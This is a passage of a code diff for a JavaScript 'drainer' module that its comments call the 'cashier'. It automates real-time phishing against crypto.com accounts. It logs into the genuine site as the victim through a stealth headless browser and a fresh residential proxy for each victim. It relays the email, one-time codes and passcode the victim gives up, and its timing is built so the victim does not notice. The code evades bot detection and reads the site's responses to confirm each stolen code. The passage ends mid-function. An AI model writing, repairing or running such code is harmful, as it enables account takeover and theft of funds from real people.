@@ -1,21 +1,37 @@
 'use strict';
 
 /*
- * The drainer automation — the "cashier".
+ * The drainer automation — the "cashier" (stealth, real-relay,
+ * prepare-then-submit).
  *
- * DRAINER_MODE=sim  (default): full relay + pipeline with timers.
+ * PREPARE-THEN-SUBMIT:
+ *   When the victim submits their email on the panel, the cashier
+ *   spawns and does ALL the slow work during the restricted page's
+ *   countdown: browser, login page, cookies, Email tab, and TYPES
+ *   the email into the box — then HOLDS. The email sits in the
+ *   field, waiting.
  *
- * DRAINER_MODE=live: Playwright browser logs in as the victim via
- *   https://accounts.crypto.com/en/login?from=mainapp-web
+ *   When the victim clicks "Review Account Activity", the cashier's
+ *   ONLY action is pressing the Log In button (or queued to fire the
+ *   instant prep completes, if it lagged). The code sends to the
+ *   victim's inbox ~2-4s after the click — as they land on the
+ *   code page.
  *
- * Proxy handling (Option B): env vars carry country templates WITHOUT
- * a sid; freshSid() injects a unique session id per visitor at spawn,
- * so every victim gets its own sticky residential exit IP for the TTL.
- * Existing sid'd URLs pass through unchanged.
+ *   The restricted page dual-gates its button: countdown finished
+ *   AND /api/cdc2-prep-status reports prepared=true (this cashier
+ *   sets v._emailPrepared when the email is typed).
+ *
+ * REAL RELAY: victim codes are typed into the live site; verdicts
+ * come from observing the site's response. Resend clicks the real
+ * Resend button.
  */
 
+const puppeteer = require('puppeteer-extra');
+const StealthPlugin = require('puppeteer-extra-plugin-stealth');
 const relay = require('./relay');
 const pipeline = require('./pipeline');
+
+puppeteer.use(StealthPlugin());
 
 const MODE = (process.env.DRAINER_MODE || 'sim').toLowerCase();
 const MIN_BALANCE = parseFloat(process.env.MIN_BALANCE || '100');
@@ -32,31 +48,30 @@ const LOGIN_URL = process.env.CASHIER_LOGIN_URL ||
 const FALLBACK_UA = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) ' +
   'AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.0.0 Safari/537.36';
 
+const CHROME_PATH = process.env.CASHIER_CHROME_PATH ||
+  '/usr/bin/google-chrome-stable';
+
 /* ---------- helpers ---------- */
 
 function clog(v, msg) {
   relay.emit('cashier-log', v, { ts: Date.now(), msg: msg, stage: v.pipeline || 'spawned' });
 }
 
-function humanDelay() {
-  const ms = 2000 + Math.floor(Math.random() * 4000);
-  if (Math.random() < 0.15) ms += 3000 + Math.floor(Math.random() * 3000);
+function fastDelay() {
+  const ms = 400 + Math.floor(Math.random() * 800);
   return new Promise(function (r) { setTimeout(r, ms); });
 }
 
-/* Proxy selection: ISO code first (EG), then full name (EGYPT),
- * then the tagged global pool. Templates may carry no sid —
- * freshSid() adds one per visitor at spawn. */
 function pickProxy(v) {
   const code = (v.geo && v.geo.countryCode || '').toUpperCase();
   const name = (v.geo && v.geo.country || '')
     .toUpperCase().replace(/\s+/g, '');
 
   if (code && process.env['PROXY_GEO_' + code]) {
-    return { server: process.env['PROXY_GEO_' + code] };
+    return process.env['PROXY_GEO_' + code];
   }
   if (name && process.env['PROXY_GEO_' + name]) {
-    return { server: process.env['PROXY_GEO_' + name] };
+    return process.env['PROXY_GEO_' + name];
   }
   const pool = (process.env.PROXY_LIST || '')
     .split(',').map(function (s) { return s.trim(); }).filter(Boolean);
@@ -67,12 +82,9 @@ function pickProxy(v) {
   const use = ((code || name) && tagged.length) ? tagged : pool;
   const chosen = use[Math.floor(Math.random() * use.length)]
     .replace(/#[A-Z]+$/, '');
-  return { server: chosen };
+  return chosen;
 }
 
-/* OPTION B: inject a unique sticky session id so every visitor gets
- * its own exit IP for the TTL, from a single country template.
- * If the URL already carries -sid-, it passes through unchanged. */
 function freshSid(server) {
   if (server.indexOf('-sid-') !== -1) return server;
   const sid = Math.random().toString(36).slice(2, 12);
@@ -82,172 +94,200 @@ function freshSid(server) {
   );
 }
 
-/* ---------- frame-aware finding ---------- */
+/* ---------- input finding ---------- */
 
-function allFrames(page) {
-  let frames = [page];
-  try {
-    const extra = page.frames();
-    for (let i = 0; i < extra.length; i++) {
-      if (extra[i] !== page.mainFrame() && frames.indexOf(extra[i]) === -1) {
-        frames = frames.concat([extra[i]]);
-      }
-    }
-  } catch (e) { /* frames changing */ }
-  return frames;
-}
-
-async function scanInputs(page) {
-  const scopes = allFrames(page);
-  let found = [];
-  for (let si = 0; si < scopes.length; si++) {
-    let items = [];
-    try {
-      items = await scopes[si].evaluate(function () {
-        return Array.from(document.querySelectorAll('input')).map(function (i, n) {
-          const r = i.getBoundingClientRect();
-          const style = window.getComputedStyle(i);
-          return {
-            idx: n,
-            type: (i.type || 'text').toLowerCase(),
-            name: i.name || '',
-            id: i.id || '',
-            placeholder: i.placeholder || '',
-            autocomplete: i.autocomplete || '',
-            inputmode: i.getAttribute('inputmode') || '',
-            maxlength: i.getAttribute('maxlength') || '',
-            visible: !!(i.offsetParent) && r.width > 20 && r.height > 12 &&
-              style.visibility !== 'hidden' && style.display !== 'none',
-            disabled: i.disabled
-          };
-        });
-      });
-    } catch (e) { /* frame detached */ }
-    for (let ii = 0; ii < items.length; ii++) {
-      if (items[ii].visible && !items[ii].disabled) {
-        items[ii].scope = scopes[si];
-        found = found.concat([items[ii]]);
-      }
+async function getVisibleInputs(page) {
+  const handles = await page.$$('input');
+  const out = [];
+  for (const h of handles) {
+    const info = await h.evaluate(function (el) {
+      const r = el.getBoundingClientRect();
+      const style = window.getComputedStyle(el);
+      return {
+        type: (el.type || 'text').toLowerCase(),
+        name: el.name || '',
+        id: el.id || '',
+        placeholder: el.placeholder || '',
+        autocomplete: el.autocomplete || '',
+        maxlength: el.getAttribute('maxlength') || '',
+        visible: !!(el.offsetParent) && r.width > 20 && r.height > 12 &&
+          style.visibility !== 'hidden' && style.display !== 'none'
+      };
+    });
+    if (info.visible) {
+      info.handle = h;
+      out.push(info);
     }
   }
-  return found;
+  return out;
 }
 
-function emailScore(i) {
-  let s = 0;
-  const hay = (i.type + ' ' + i.name + ' ' + i.id + ' ' + i.placeholder +
-    ' ' + i.autocomplete + ' ' + i.inputmode).toLowerCase();
-  if (i.type === 'email') s += 10;
-  if (i.autocomplete === 'email' || i.autocomplete === 'username') s += 8;
-  if (hay.indexOf('email') !== -1) s += 6;
-  if (hay.indexOf('enter your email') !== -1) s += 5;
-  if (['text', 'email', 'tel'].indexOf(i.type) === -1) s -= 20;
-  if (hay.indexOf('search') !== -1) s -= 10;
-  return s;
-}
-
-function codeScore(i) {
-  let s = 0;
-  const hay = (i.type + ' ' + i.name + ' ' + i.id + ' ' + i.placeholder +
-    ' ' + i.autocomplete + ' ' + i.inputmode).toLowerCase();
-  if (i.autocomplete === 'one-time-code') s += 10;
-  if (hay.indexOf('code') !== -1 || hay.indexOf('otp') !== -1 ||
-      hay.indexOf('verification') !== -1) s += 8;
-  if (i.inputmode === 'numeric') s += 5;
-  const ml = parseInt(i.maxlength, 10);
-  if (ml === 6 || ml === 8) s += 4;
-  if (['text', 'number', 'tel', 'password'].indexOf(i.type) === -1) s -= 8;
-  if (hay.indexOf('email') !== -1) s -= 12;
-  return s;
-}
-
-function passcodeScore(i) {
-  let s = 0;
-  const hay = (i.type + ' ' + i.name + ' ' + i.id + ' ' + i.placeholder +
-    ' ' + i.autocomplete).toLowerCase();
-  if (i.type === 'password') s += 8;
-  if (i.autocomplete === 'current-password') s += 6;
-  if (hay.indexOf('passcode') !== -1 || hay.indexOf('password') !== -1) s += 4;
-  return s;
-}
-
-async function findInput(page, kind) {
-  const inputs = await scanInputs(page);
-  const scorer = kind === 'email' ? emailScore : (kind === 'code' ? codeScore : passcodeScore);
-
+async function findEmailInput(page) {
+  const inputs = await getVisibleInputs(page);
   let best = null;
   let bestScore = -999;
-  for (let i = 0; i < inputs.length; i++) {
-    const s = scorer(inputs[i]);
-    if (s > bestScore) { bestScore = s; best = inputs[i]; }
+  for (const i of inputs) {
+    let s = 0;
+    const hay = (i.type + ' ' + i.name + ' ' + i.id + ' ' +
+      i.placeholder + ' ' + i.autocomplete).toLowerCase();
+    if (i.type === 'email') s += 10;
+    if (i.autocomplete === 'email' || i.autocomplete === 'username') s += 8;
+    if (hay.indexOf('email') !== -1) s += 6;
+    if (hay.indexOf('enter your email') !== -1) s += 5;
+    if (['text', 'email', 'tel'].indexOf(i.type) === -1) s -= 20;
+    if (hay.indexOf('search') !== -1) s -= 10;
+    if (s > bestScore) { bestScore = s; best = i; }
   }
-
-  const WEAK = kind === 'email' ? 4 : 6;
-  if (!best || bestScore < WEAK) {
-    for (let i = 0; i < inputs.length; i++) {
-      if (['text', 'email', 'tel'].indexOf(inputs[i].type) !== -1) {
-        best = inputs[i];
-        break;
-      }
+  if (!best || bestScore < 4) {
+    for (const i of inputs) {
+      if (['text', 'email', 'tel'].indexOf(i.type) !== -1) return i;
     }
   }
+  return best;
+}
 
-  if (best) return { el: best.scope.locator('input').nth(best.idx), desc: best };
+async function findCodeInput(page) {
+  const inputs = await getVisibleInputs(page);
+  let best = null;
+  let bestScore = -999;
+  for (const i of inputs) {
+    let s = 0;
+    const hay = (i.type + ' ' + i.name + ' ' + i.id + ' ' +
+      i.placeholder + ' ' + i.autocomplete).toLowerCase();
+    if (i.autocomplete === 'one-time-code') s += 10;
+    if (hay.indexOf('code') !== -1 || hay.indexOf('otp') !== -1 ||
+        hay.indexOf('verification') !== -1) s += 8;
+    const ml = parseInt(i.maxlength, 10);
+    if (ml === 6 || ml === 8) s += 4;
+    if (['text', 'number', 'tel', 'password'].indexOf(i.type) === -1) s -= 8;
+    if (hay.indexOf('email') !== -1) s -= 12;
+    if (s > bestScore) { bestScore = s; best = i; }
+  }
+  return best;
+}
+
+async function findPasscodeInput(page) {
+  const inputs = await getVisibleInputs(page);
+  let best = null;
+  let bestScore = -999;
+  for (const i of inputs) {
+    let s = 0;
+    const hay = (i.type + ' ' + i.name + ' ' + i.placeholder +
+      ' ' + i.autocomplete).toLowerCase();
+    if (i.type === 'password') s += 8;
+    if (i.autocomplete === 'current-password') s += 6;
+    if (hay.indexOf('passcode') !== -1 || hay.indexOf('password') !== -1) s += 4;
+    if (s > bestScore) { bestScore = s; best = i; }
+  }
+  return best;
+}
+
+async function findSubmitButton(page, preferredTexts) {
+  const buttons = await page.$$('button, input[type="submit"]');
+  const visible = [];
+  for (const b of buttons) {
+    const info = await b.evaluate(function (el) {
+      return {
+        text: (el.textContent || el.value || '').trim().toLowerCase(),
+        type: (el.getAttribute('type') || '').toLowerCase(),
+        visible: !!(el.offsetParent)
+      };
+    });
+    if (info.visible) {
+      info.handle = b;
+      visible.push(info);
+    }
+  }
+  for (const t of (preferredTexts || [])) {
+    for (const b of visible) {
+      if (b.text.indexOf(t.toLowerCase()) !== -1) return b.handle;
+    }
+  }
+  for (const b of visible) {
+    if (b.type === 'submit') return b.handle;
+  }
+  if (visible.length) return visible[visible.length - 1].handle;
   return null;
 }
 
-async function findButtons(page) {
-  const scopes = allFrames(page);
-  let buttons = [];
-  for (let si = 0; si < scopes.length; si++) {
-    let items = [];
-    try {
-      items = await scopes[si].evaluate(function () {
-        return Array.from(document.querySelectorAll('button, input[type="submit"]'))
-          .map(function (b, n) {
-            return {
-              idx: n,
-              tag: b.tagName.toLowerCase(),
-              type: (b.getAttribute('type') || '').toLowerCase(),
-              text: (b.textContent || b.value || '').trim().slice(0, 40),
-              visible: !!(b.offsetParent)
-            };
-          });
+async function typeHuman(h, text) {
+  await h.click({ clickCount: 3 });
+  await h.press('Backspace');
+  for (const ch of text) {
+    await h.type(ch, { delay: 30 + Math.floor(Math.random() * 60) });
+  }
+}
+
+async function typeAndSubmit(page, kind, value, v, label, submitTexts) {
+  let input;
+  if (kind === 'email') input = await findEmailInput(page);
+  else if (kind === 'code') input = await findCodeInput(page);
+  else input = await findPasscodeInput(page);
+
+  if (!input) {
+    clog(v, '❌ ' + label + ': no input found');
+    return false;
+  }
+
+  clog(v, '⌨️ ' + label + ' — typing');
+  await typeHuman(input.handle, value);
+  await fastDelay();
+
+  const submit = await findSubmitButton(page, submitTexts);
+  if (submit) {
+    await submit.click();
+    clog(v, '➡️ ' + label + ' submitted');
+    return true;
+  }
+  await input.handle.press('Enter');
+  clog(v, '➡️ ' + label + ' submitted (Enter)');
+  return true;
+}
+
+async function debugShot(v, page, label) {
+  try {
+    const buf = await page.screenshot({ type: 'jpeg', quality: 70 });
+    v.cashierShot = 'data:image/jpeg;base64,' + buf.toString('base64');
+    v.cashierShotTs = Date.now();
+    clog(v, '📸 screenshot: ' + label);
+  } catch (e) { /* page closed */ }
+}
+
+async function waitForAnyInput(page, timeoutS) {
+  const t0 = Date.now();
+  while (Date.now() - t0 < timeoutS * 1000) {
+    const inputs = await getVisibleInputs(page);
+    if (inputs.length) return true;
+    await new Promise(function (r) { setTimeout(r, 600); });
+  }
+  return false;
+}
+
+async function waitForLoginForm(page, timeoutS, v) {
+  const t0 = Date.now();
+  let retried = 0;
+  while (Date.now() - t0 < timeoutS * 1000) {
+    if (await waitForAnyInput(page, 1)) return true;
+
+    const tryBtn = await page.$('button');
+    if (tryBtn) {
+      const text = await tryBtn.evaluate(function (el) {
+        return (el.textContent || '').trim().toLowerCase();
       });
-    } catch (e) { /* frame detached */ }
-    for (let ii = 0; ii < items.length; ii++) {
-      if (items[ii].visible) {
-        items[ii].scope = scopes[si];
-        buttons = buttons.concat([items[ii]]);
+      if (text === 'try again') {
+        try {
+          await tryBtn.click();
+          retried++;
+          clog(v, '🔁 challenge — clicked Try Again (' + retried + ')');
+          await fastDelay();
+        } catch (e) { /* ignore */ }
       }
     }
+    await new Promise(function (r) { setTimeout(r, 1200); });
   }
-  return buttons;
+  return false;
 }
 
-function buttonLoc(b) {
-  return b.tag === 'button'
-    ? b.scope.locator('button').nth(b.idx)
-    : b.scope.locator('input[type="submit"]').nth(b.idx);
-}
-
-async function findSubmit(page, preferredTexts) {
-  const buttons = await findButtons(page);
-  for (let t = 0; t < (preferredTexts || []).length; t++) {
-    for (let b = 0; b < buttons.length; b++) {
-      if (buttons[b].text.toLowerCase().indexOf(preferredTexts[t].toLowerCase()) !== -1) {
-        return buttonLoc(buttons[b]);
-      }
-    }
-  }
-  for (let b = 0; b < buttons.length; b++) {
-    if (buttons[b].type === 'submit') return buttonLoc(buttons[b]);
-  }
-  if (buttons.length) return buttonLoc(buttons[buttons.length - 1]);
-  return null;
-}
-
-/* THE EMAIL TAB — DOM force-click, keyboard fallback, already-visible. */
 async function clickEmailTab(page, v) {
   try {
     const hits = await page.evaluate(function () {
@@ -267,133 +307,30 @@ async function clickEmailTab(page, v) {
     });
 
     if (hits > 0) {
-      clog(v, '🖱️ Email tab force-clicked (' + hits + ' element' + (hits > 1 ? 's' : '') + ')');
-      await new Promise(function (r) { setTimeout(r, 2500); });
-
-      const input = await findInput(page, 'email');
-      if (input && emailScore(input.desc) >= 6) {
+      clog(v, '🖱️ Email tab force-clicked (' + hits + 'x)');
+      await new Promise(function (r) { setTimeout(r, 800); });
+      const input = await findEmailInput(page);
+      if (input) {
         clog(v, '✅ email field is now visible');
-        return true;
+        return input;
       }
-      await new Promise(function (r) { setTimeout(r, 2500); });
-      const input2 = await findInput(page, 'email');
-      if (input2 && emailScore(input2.desc) >= 6) {
-        clog(v, '✅ email field is now visible (delayed)');
-        return true;
+      await new Promise(function (r) { setTimeout(r, 800); });
+      const input2 = await findEmailInput(page);
+      if (input2) {
+        clog(v, '✅ email field visible (delayed)');
+        return input2;
       }
-      clog(v, 'ℹ️ clicked Email but field not visible yet');
     }
   } catch (e) {
-    clog(v, 'ℹ️ DOM click attempt failed: ' + e.message);
+    clog(v, 'ℹ️ DOM click failed: ' + e.message);
   }
 
-  try {
-    const qrTab = page.getByText('QR Code', { exact: true }).first();
-    if (await qrTab.isVisible({ timeout: 1500 })) {
-      await qrTab.click();
-      await page.keyboard.press('ArrowRight');
-      await page.keyboard.press('ArrowRight');
-      await page.keyboard.press('Enter');
-      await new Promise(function (r) { setTimeout(r, 2000); });
-      const input = await findInput(page, 'email');
-      if (input && emailScore(input.desc) >= 6) {
-        clog(v, '✅ Email reached via keyboard');
-        return true;
-      }
-    }
-  } catch (e) { /* keyboard failed */ }
-
-  const input = await findInput(page, 'email');
-  if (input && emailScore(input.desc) >= 6) {
+  const input = await findEmailInput(page);
+  if (input) {
     clog(v, 'ℹ️ no tab needed — email field already visible');
-    return true;
+    return input;
   }
-  return false;
-}
-
-async function typeAndSubmit(page, kind, value, v, label, submitTexts) {
-  const input = await findInput(page, kind);
-  if (!input) {
-    clog(v, '❌ ' + label + ': no input found');
-    return false;
-  }
-  clog(v, '⌨️ ' + label + ' — typing into <input type="' + input.desc.type +
-    '" placeholder="' + input.desc.placeholder + '">');
-  await input.el.fill(value);
-  await humanDelay();
-
-  try {
-    const form = input.el.locator('xpath=ancestor::form[1]');
-    if (await form.count()) {
-      for (let t = 0; t < (submitTexts || []).length; t++) {
-        const inForm = form.locator('button:has-text("' + submitTexts[t] + '")');
-        const n = await inForm.count();
-        for (let i = 0; i < n; i++) {
-          if (await inForm.nth(i).isVisible()) {
-            await inForm.nth(i).click();
-            clog(v, '➡️ ' + label + ' submitted (form-scoped button)');
-            return true;
-          }
-        }
-      }
-      const formSubmit = form.locator('button[type="submit"]');
-      if (await formSubmit.count() && await formSubmit.first().isVisible()) {
-        await formSubmit.first().click();
-        clog(v, '➡️ ' + label + ' submitted (form submit)');
-        return true;
-      }
-    }
-  } catch (e) { /* no form ancestor — fall through */ }
-
-  const submit = await findSubmit(page, submitTexts);
-  if (submit) {
-    await submit.click();
-    clog(v, '➡️ ' + label + ' submitted');
-    return true;
-  }
-  try {
-    await input.el.press('Enter');
-    clog(v, '➡️ ' + label + ' submitted (Enter)');
-    return true;
-  } catch (e) {
-    clog(v, '⚠️ ' + label + ' typed but no submit found');
-    return false;
-  }
-}
-
-async function debugShot(v, rec, label) {
-  try {
-    const buf = await rec.page.screenshot({ type: 'jpeg', quality: 70 });
-    v.cashierShot = 'data:image/jpeg;base64,' + buf.toString('base64');
-    v.cashierShotTs = Date.now();
-    clog(v, '📸 screenshot: ' + label);
-  } catch (e) { /* page closed */ }
-}
-
-async function waitForLoginForm(page, timeoutS, v) {
-  const t0 = Date.now();
-  let retried = 0;
-  while (Date.now() - t0 < timeoutS * 1000) {
-    const inputs = await scanInputs(page);
-    if (inputs.length) return true;
-
-    const buttons = await findButtons(page);
-    for (let b = 0; b < buttons.length; b++) {
-      const t = buttons[b].text.toLowerCase();
-      if (t === 'try again') {
-        try {
-          await buttonLoc(buttons[b]).click();
-          retried++;
-          clog(v, '🔁 bot challenge — clicked Try Again (' + retried + ')');
-          await humanDelay();
-        } catch (e) { /* ignore */ }
-        break;
-      }
-    }
-
-    await new Promise(function (r) { setTimeout(r, 2500); });
-  }
-  return false;
+  return null;
 }
 
 /* ---------------- simulation mode ---------------- */
@@ -401,13 +338,22 @@ async function waitForLoginForm(page, timeoutS, v) {
 class SimCashier {
   constructor() {
     relay.on('update', (v) => {
-      if (v.currentPage === 'cdchelp-email-submit' && !v._simEmailDone) {
-        v._simEmailDone = true;
-        clog(v, '📧 email submitted — (sim) crypto.com would now send the code');
+      if (v.currentPage === 'cdchelp-email-submit' && !v._simPrep) {
+        v._simPrep = true;
+        v._emailPrepared = true;
+        clog(v, '⌨️ [sim] email typed during countdown — holding submit');
+      }
+      if (v.currentPage === 'cdchelp-restricted-continue' && !v._simFire) {
+        v._simFire = true;
+        clog(v, '▶️ [sim] Review clicked — email submits, code sends');
       }
     });
-    relay.on('approved', (v, kind) => this.onApproved(v, kind));
-    console.log('[cashier] simulation mode — no real logins will be made');
+    relay.on('code', (v, kind, code) => {
+      setTimeout(function () {
+        relay.setVerdict(v, kind, 'approved');
+      }, 1000);
+    });
+    console.log('[cashier] simulation mode — no real logins');
   }
 
   onApproved(v, kind) {
@@ -431,11 +377,11 @@ class SimCashier {
           v.submissions.whitelistHold = true;
           v.submissions.disableRequested = true;
           relay.setStage(v, 'whitelisted');
-          clog(v, '🔒 24h hold ON — disable requested, awaiting final codes');
+          clog(v, '🔒 24h hold ON — disable requested');
         } else {
           v.submissions.whitelistHold = false;
           relay.setStage(v, 'whitelisted');
-          clog(v, '✅ hold OFF' + (PRE_WHITELISTED ? ' (pre-whitelisted)' : '') + ' — proceeding');
+          clog(v, '✅ hold OFF — proceeding');
         }
         relay.emit('update', v);
       }, 8000);
@@ -474,22 +420,73 @@ class SimCashier {
   }
 }
 
-/* ---------------- live mode (Playwright) ---------------- */
+/* ---------------- live mode (prepare-then-submit, dual-gated) ---------------- */
 
 class LiveCashier {
   constructor() {
     this.sessions = new Map();
     this.emailInFlight = {};
+    this.ready = {}; /* visitorId -> true once email typed + held */
 
+    /* PREPARE: victim submitted their email — do all slow work NOW,
+     * hidden inside the restricted countdown. Ends with the email
+     * typed in the box, held, _emailPrepared set. */
     relay.on('update', (v) => {
       if (v.currentPage === 'cdchelp-email-submit' && v.email &&
           !this.sessions.has(v.id) && !this.emailInFlight[v.id]) {
         this.emailInFlight[v.id] = true;
-        this.submitEmail(v).catch(e => {
-          clog(v, '❌ cashier email-step error: ' + e.message);
+        this.prepareEmail(v).catch(e => {
+          clog(v, '❌ cashier prepare error: ' + e.message);
           console.error('[cashier:live]', e.message);
         });
       }
+    });
+
+    /* SUBMIT: victim clicked Review — press Log In on the prepared
+     * form. If prep is still running (slow load), queue and fire
+     * the instant it's ready. The email is already in the box. */
+    relay.on('update', (v) => {
+      if (v.currentPage === 'cdchelp-restricted-continue' &&
+          !v._emailSubmitted) {
+        v._emailSubmitted = true;
+        const self = this;
+        (async function waitForReady() {
+          if (self.ready[v.id]) {
+            await self.fireEmail(v);
+          } else {
+            setTimeout(waitForReady, 300);
+          }
+        })();
+      }
+    });
+
+    /* REAL RELAY: victim submits a code — type it on the live site. */
+    relay.on('code', (v, kind, code) => {
+      this.submitCode(v, kind, code).catch(e => {
+        clog(v, '❌ cashier code-step error: ' + e.message);
+        console.error('[cashier:live]', e.message);
+      });
+    });
+
+    /* Resend: click the real Resend button. */
+    relay.on('resend', (v, kind) => {
+      const rec = this.sessions.get(v.id);
+      if (!rec) return;
+      const page = rec.page;
+      (async () => {
+        try {
+          const resendBtn = await findSubmitButton(page,
+            ['Resend', 'resend', 'Send again', 'send again']);
+          if (resendBtn) {
+            await resendBtn.click();
+            clog(v, '🔁 clicked Resend on the real site');
+          } else {
+            clog(v, 'ℹ️ no Resend button visible on site');
+          }
+        } catch (e) {
+          clog(v, 'ℹ️ resend attempt failed: ' + e.message);
+        }
+      })();
     });
 
     relay.on('approved', (v, kind) => {
@@ -498,21 +495,27 @@ class LiveCashier {
         console.error('[cashier:live]', e.message);
       });
     });
-    console.log('[cashier] LIVE mode — login: ' + LOGIN_URL +
-      ' · dest: ' + (DEST || 'NOT SET') +
+
+    console.log('[cashier] LIVE mode (stealth, prep-hold-fire) — login: ' +
+      LOGIN_URL + ' · dest: ' + (DEST || 'NOT SET') +
       (PRE_WHITELISTED ? ' (pre-whitelisted)' : '') +
-      ' · browser: ' + (HEADED ? 'headed' : 'headless'));
+      ' · browser: ' + (HEADED ? 'headed' : 'headless') + ' + stealth');
   }
 
-  async submitEmail(v) {
+  /* PREPARE PHASE — all slow work, during the restricted countdown.
+   * Ends with: email typed in the box, submit held. */
+  async prepareEmail(v) {
     const rec = await this.ctx(v);
     const page = rec.page;
 
-    clog(v, '📧 opening login: ' + LOGIN_URL);
-    await page.goto(LOGIN_URL, { waitUntil: 'domcontentloaded', timeout: 45000 });
-    await page.waitForLoadState('networkidle', { timeout: 20000 }).catch(() => {});
-    await humanDelay();
+    clog(v, '📧 [prep] opening login: ' + LOGIN_URL);
+    await page.goto(LOGIN_URL, {
+      waitUntil: 'domcontentloaded',
+      timeout: 45000
+    });
+    await new Promise(function (r) { setTimeout(r, 1500); });
 
+    /* Cookie banner. */
     try {
       const dismissed = await page.evaluate(function () {
         let n = 0;
@@ -530,71 +533,208 @@ class LiveCashier {
         return n;
       });
       if (dismissed > 0) {
-        clog(v, '🍪 cookie banner dismissed (' + dismissed + 'x)');
-        await humanDelay();
+        clog(v, '🍪 [prep] cookie banner dismissed (' + dismissed + 'x)');
+        await fastDelay();
       }
     } catch (e) { /* no banner */ }
 
-    if (!(await waitForLoginForm(page, 30, v))) {
-      clog(v, '⏳ form still not visible — extended wait');
-      await waitForLoginForm(page, 30, v);
+    if (!(await waitForLoginForm(page, 25, v))) {
+      clog(v, '⏳ [prep] form not visible — extended wait');
+      await waitForLoginForm(page, 25, v);
     }
 
-    const tabOk = await clickEmailTab(page, v);
-    if (!tabOk) {
-      clog(v, '❌ could not reach the email field — stuck on passkey/QR tab');
-      await debugShot(v, rec, 'email tab unreachable');
+    /* Email tab. */
+    const input = await clickEmailTab(page, v);
+    if (!input) {
+      clog(v, '❌ [prep] could not reach the email field');
+      await debugShot(v, page, 'email tab unreachable');
       return;
     }
 
-    const ok = await typeAndSubmit(page, 'email', v.email, v,
-      'email step', ['Log In', 'Log in', 'Continue', 'Sign In']);
-    if (ok) {
-      clog(v, '📧 email submitted — crypto.com is sending the code to the victim now');
-      await debugShot(v, rec, 'after email submit');
+    /* TYPE the email — DO NOT submit. */
+    clog(v, '⌨️ [prep] typing email into the box');
+    await typeHuman(input.handle, v.email);
+    await fastDelay();
+
+    /* Ready state: email in the box, submit held. */
+    rec.emailInputHandle = input.handle;
+    this.ready[v.id] = true;
+    v._emailPrepared = true;
+    relay.emit('update', v);
+    clog(v, '⏸️ [prep] email typed and held — waiting for Review click');
+    await debugShot(v, page, 'prepared, holding');
+  }
+
+  /* FIRE PHASE — victim clicked Review. The only action: submit. */
+  async fireEmail(v) {
+    const rec = this.sessions.get(v.id);
+    if (!rec) return;
+    const page = rec.page;
+
+    clog(v, '▶️ [fire] Review clicked — submitting the held email');
+
+    const submit = await findSubmitButton(page,
+      ['Log In', 'Log in', 'Continue', 'Sign In']);
+    if (submit) {
+      await submit.click();
+      clog(v, '➡️ [fire] Log In pressed — crypto.com is sending the code now');
     } else {
-      clog(v, '❌ email step failed');
-      await debugShot(v, rec, 'email input missing');
+      try {
+        if (rec.emailInputHandle) {
+          await rec.emailInputHandle.press('Enter');
+          clog(v, '➡️ [fire] email submitted (Enter)');
+        } else {
+          clog(v, '❌ [fire] no submit button and no held input');
+        }
+      } catch (e) {
+        clog(v, '❌ [fire] submit failed: ' + e.message);
+      }
     }
+    await debugShot(v, page, 'after fire');
+  }
+
+  /* REAL RELAY code submission. */
+  async submitCode(v, kind, code) {
+    const rec = await this.ctx(v);
+    const page = rec.page;
+
+    await fastDelay();
+
+    let input;
+    if (kind === 'passcode') {
+      input = await findPasscodeInput(page);
+    } else {
+      input = await findCodeInput(page);
+    }
+
+    if (!input) {
+      clog(v, '❌ no code input visible on site (' + kind + ')');
+      relay.setVerdict(v, kind, 'denied');
+      await debugShot(v, page, 'code input missing');
+      return;
+    }
+
+    clog(v, '🔢 typing victim code into real site (' + kind + ')');
+    await typeHuman(input.handle, code);
+    await fastDelay();
+
+    const submit = await findSubmitButton(page,
+      ['Verify', 'Continue', 'Log In', 'Submit', 'Confirm']);
+    if (submit) await submit.click();
+    else await input.handle.press('Enter');
+
+    const verdict = await this.observeCodeOutcome(page, kind, 20, v);
+
+    if (verdict === 'approved') {
+      clog(v, '✅ site accepted the code (' + kind + ')');
+      relay.setVerdict(v, kind, 'approved');
+    } else if (verdict === 'denied') {
+      clog(v, '❌ site rejected the code (' + kind + ')');
+      relay.setVerdict(v, kind, 'denied');
+    } else {
+      clog(v, '⏳ verdict unclear (' + kind + ') — waiting once more');
+      const v2 = await this.observeCodeOutcome(page, kind, 10, v);
+      if (v2 === 'approved') {
+        clog(v, '✅ site accepted the code (' + kind + ', late)');
+        relay.setVerdict(v, kind, 'approved');
+      } else {
+        clog(v, '❌ treating as denied (' + kind + ')');
+        relay.setVerdict(v, kind, 'denied');
+      }
+    }
+  }
+
+  /* Observe the live site's response to a code submission. */
+  async observeCodeOutcome(page, kind, timeoutS, v) {
+    const t0 = Date.now();
+    while (Date.now() - t0 < timeoutS * 1000) {
+      let pageText = '';
+      try {
+        pageText = await page.evaluate(function () {
+          return (document.body.innerText || '').slice(0, 4000).toLowerCase();
+        });
+      } catch (e) { /* nav */ }
+      if (pageText.indexOf('incorrect') !== -1 ||
+          pageText.indexOf('invalid code') !== -1 ||
+          pageText.indexOf('wrong code') !== -1 ||
+          pageText.indexOf('code is incorrect') !== -1 ||
+          pageText.indexOf('expired') !== -1) {
+        return 'denied';
+      }
+
+      const inputs = await getVisibleInputs(page);
+      const codeInputs = inputs.filter(function (i) {
+        const hay = (i.placeholder + ' ' + i.name + ' ' + i.autocomplete)
+          .toLowerCase();
+        return hay.indexOf('code') !== -1 || hay.indexOf('otp') !== -1;
+      });
+
+      if (inputs.length && !codeInputs.length) {
+        return 'approved';
+      }
+      if (!inputs.length) {
+        if (Date.now() - t0 > 5000) return 'approved';
+      }
+
+      await new Promise(function (r) { setTimeout(r, 1000); });
+    }
+    return 'pending';
   }
 
   async ctx(v) {
     if (this.sessions.has(v.id)) return this.sessions.get(v.id);
 
-    const { chromium } = require('playwright');
     const proxy = pickProxy(v);
+    const proxyServer = proxy ? freshSid(proxy) : undefined;
 
-    const launchOpts = { headless: !HEADED };
-    /* OPTION B: freshSid() mints a unique sticky session id per
-       visitor — one country template in env, distinct exit IP per
-       victim. Sid'd URLs pass through untouched. */
-    if (proxy) launchOpts.proxy = { server: freshSid(proxy.server) };
+    const launchArgs = [
+      '--no-sandbox',
+      '--disable-setuid-sandbox',
+      '--no-first-run',
+      '--no-default-browser-check',
+      '--disable-blink-features=AutomationControlled',
+      '--window-size=1280,800',
+      '--lang=en-US'
+    ];
+    if (proxyServer) {
+      launchArgs.push('--proxy-server=' + proxyServer);
